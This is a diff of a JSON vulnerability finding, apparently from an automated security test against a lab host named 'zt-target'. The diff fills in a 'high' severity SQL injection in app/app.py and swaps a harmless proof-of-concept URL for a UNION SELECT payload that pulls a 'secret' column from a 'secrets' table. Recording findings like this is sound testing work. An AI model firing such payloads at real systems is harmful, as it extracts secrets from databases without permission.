@@ -1,19 +1,19 @@
 {
  "id": "20261201-090000-gr01-003",
  "class": "injection",
- "title": "Candidate 3",
+ "title": "SQL injection in /items via id",
  "severity": "high",
  "cwe": "",
  "location": {
   "file": "app/app.py",
   "line": 12,
-  "route": ""
+  "route": "/items?id=0%20UNION%20SELECT%20secret,2%20FROM%20secrets--"
  },
  "poc": {
   "requests": [
    {
     "method": "GET",
-    "url": "http://zt-target:5000/items?id=2"
+    "url": "http://zt-target:5000/items?id=0%20UNION%20SELECT%20secret,2%20FROM%20secrets--"
    }
   ],
   "expect": [
